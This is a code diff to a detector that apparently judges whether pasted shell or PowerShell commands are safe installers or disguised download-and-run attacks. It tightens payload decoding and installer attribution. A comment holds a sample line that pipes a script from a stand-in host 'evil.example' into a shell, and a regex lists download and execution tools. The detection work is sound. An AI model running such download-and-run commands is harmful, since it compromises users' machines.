@@ -14,7 +14,11 @@ import { analyzeUrlInternal } from './url.ts';
 
 /** Maximum nesting when decoding payloads inside payloads. */
 const MAX_DEPTH = 2;
-const MAX_PAYLOADS = 5;
+/**
+ * Encoded or hidden payloads decoded per command. 0.1.37: raised from 5 (five harmless encoded commands hid a
+ * sixth that downloads and runs); when the budget is used up the verdict is marked incomplete, never calm.
+ */
+const MAX_PAYLOADS = 12;
 /** Addresses in one command that are looked at (one more is extracted to notice that there are more). */
 const MAX_URLS = 10;
 
@@ -450,6 +454,24 @@ function normalizeForInstaller(url: string): string {
   return trimEndWhile(url.toLowerCase().replace(/^https?:\/\//, ''), (c) => INSTALLER_URL_TAIL.has(c));
 }
 
+/** A command segment that downloads something or pipes into a shell or iex. */
+const FETCH_OR_RUN_SEGMENT_RE =
+  /\b(?:curl|wget|aria2c|iwr|irm|invoke-webrequest|invoke-restmethod|start-bitstransfer|bitsadmin|certutil|downloadstring|downloadfile|downloaddata)\b|\|\s*(?:sudo\s+)?(?:ba|z|da|k)?sh\b|\|\s*(?:iex|invoke-expression)\b/i;
+
+/**
+ * 0.1.37 (round-5 review, ENG-N01): every segment of the command (split at ";", "&&", "||" and line breaks) that
+ * downloads something or pipes into a shell must carry one of the listed installer addresses. Before, a foreign
+ * download written without "https://" ("curl -sSf evil.example/x.sh | sh") was not extracted as an address, so a
+ * listed installer next to it made the whole line "official installer".
+ */
+function everyFetchSegmentAttributed(view: string, installerUrls: readonly string[]): boolean {
+  for (const segment of view.split(/;|&&|\|\||\r?\n/)) {
+    if (!FETCH_OR_RUN_SEGMENT_RE.test(segment)) continue;
+    if (!installerUrls.some((u) => segment.includes(u))) return false;
+  }
+  return true;
+}
+
 function knownInstallerFor(url: string): string | undefined {
   const u = normalizeForInstaller(url);
   for (const inst of KNOWN_INSTALLERS) {
@@ -523,10 +545,18 @@ export function analyzeCommandInternal(input: unknown, depth: number): Verdict {
     b.merge(inner, { evidencePrefix: `decoded ${source}: ` });
   };
 
-  ENCODED_FLAG_RE.lastIndex = 0;
+  // 0.1.37: matchAll works on its own copy of each pattern. Before, the nested analysis of a decoded payload reset
+  // the shared global patterns' lastIndex, so this loop started again from the first match, used up its budget on
+  // repeats and never reached a later payload (five harmless encoded commands hid a sixth).
   let m: RegExpExecArray | null;
   let flagCount = 0;
-  while ((m = ENCODED_FLAG_RE.exec(view)) !== null && flagCount++ < MAX_PAYLOADS) {
+  let payloadsSkipped = false;
+  for (const fm of view.matchAll(ENCODED_FLAG_RE)) {
+    if (flagCount++ >= MAX_PAYLOADS) {
+      payloadsSkipped = true;
+      break;
+    }
+    m = fm;
     const value = m[1] ?? '';
     const plain = decodePowerShellEncoded(value);
     if (plain !== undefined) {
@@ -536,32 +566,33 @@ export function analyzeCommandInternal(input: unknown, depth: number): Verdict {
       b.add('cmd.ps.encoded', { evidence: value.slice(0, 40) });
     }
   }
-  ENCODED_FLAG_RE.lastIndex = 0;
 
-  FROM_B64_LITERAL_RE.lastIndex = 0;
-  while ((m = FROM_B64_LITERAL_RE.exec(view)) !== null && decoded.length < MAX_PAYLOADS) {
+  const budgetLeft = (): boolean => {
+    if (decoded.length < MAX_PAYLOADS) return true;
+    payloadsSkipped = true;
+    return false;
+  };
+  for (m of view.matchAll(FROM_B64_LITERAL_RE)) {
+    if (!budgetLeft()) break;
     const plain = decodeBase64Text(m[1] ?? '');
     if (plain !== undefined) decodeAndMerge(plain, 'Base64 text');
   }
-  FROM_B64_LITERAL_RE.lastIndex = 0;
 
-  SHELL_B64_RE.lastIndex = 0;
-  while ((m = SHELL_B64_RE.exec(view)) !== null && decoded.length < MAX_PAYLOADS) {
+  for (m of view.matchAll(SHELL_B64_RE)) {
+    if (!budgetLeft()) break;
     const plain = decodeBase64Text(m[1] ?? m[2] ?? '');
     if (plain !== undefined) decodeAndMerge(plain, 'Base64 text');
   }
-  SHELL_B64_RE.lastIndex = 0;
 
-  APPLESCRIPT_URL_RE.lastIndex = 0;
-  while ((m = APPLESCRIPT_URL_RE.exec(view)) !== null && decoded.length < MAX_PAYLOADS) {
+  for (m of view.matchAll(APPLESCRIPT_URL_RE)) {
+    if (!budgetLeft()) break;
     const script = percentDecode(m[1] ?? '');
     b.add('cmd.mac.applescript-url', { evidence: `script: ${script.slice(0, 100)}` });
     decodeAndMerge(script, 'Script Editor link');
   }
-  APPLESCRIPT_URL_RE.lastIndex = 0;
 
-  BLOB_RE.lastIndex = 0;
-  while ((m = BLOB_RE.exec(view)) !== null && decoded.length < MAX_PAYLOADS) {
+  for (m of view.matchAll(BLOB_RE)) {
+    if (!budgetLeft()) break;
     const blob = m[0];
     if ([...seen].some((s) => s.length > 0 && blob.includes(s.slice(0, 16)))) continue;
     const plain = decodeBase64Text(blob);
@@ -570,7 +601,10 @@ export function analyzeCommandInternal(input: unknown, depth: number): Verdict {
       decodeAndMerge(plain, 'Base64 block');
     }
   }
-  BLOB_RE.lastIndex = 0;
+  if (payloadsSkipped) {
+    b.meta['payloadsSkipped'] = true;
+    b.markIncomplete();
+  }
 
   // 3. Network shares on internet hosts (FileFix / WebDAV).
   UNC_HOST_RE.lastIndex = 0;
@@ -596,7 +630,14 @@ export function analyzeCommandInternal(input: unknown, depth: number): Verdict {
   const urls = found.map((u) => u.url);
   const literal = found.map((f) => isLiteralDownloadArg(view, f));
   const installers = found.map((f, i) => (literal[i] ? knownInstallerFor(f.url) : undefined));
-  const allKnown = urls.length > 0 && !urlsOverflow && installers.every((n) => n !== undefined);
+  const allKnown =
+    urls.length > 0 &&
+    !urlsOverflow &&
+    installers.every((n) => n !== undefined) &&
+    everyFetchSegmentAttributed(
+      view,
+      found.map((f) => f.raw),
+    );
   b.meta['urls'] = urls.map((u) => safeEvidence(u, 200));
   let urlChecks = 0;
   // Download-and-run in any form: piped into a shell, or fetched and then started.
@@ -636,7 +677,9 @@ export function analyzeCommandInternal(input: unknown, depth: number): Verdict {
   } else if (depth === 0 && !DANGER_TAGS.some((t) => b.hasTag(t)) && b.findings.some((f) => !f.ruleId.startsWith('url.')) && b.findings.every((f) => INSTALLER_RULE_IDS.has(f.ruleId))) {
     // 0.1.14: an installer that is not on the list. Without this, every honest
     // `curl … | sh` from a project the list does not know was rated like an attack.
-    const host = literal.every(Boolean) && !urlsOverflow ? unlistedInstallerHost(view, urls) : undefined;
+    // 0.1.37: as above, every downloading segment must carry one of the extracted addresses.
+    const host =
+      literal.every(Boolean) && !urlsOverflow && everyFetchSegmentAttributed(view, found.map((f) => f.raw)) ? unlistedInstallerHost(view, urls) : undefined;
     if (host !== undefined) {
       b.remove(() => true);
       b.clearTag('download');
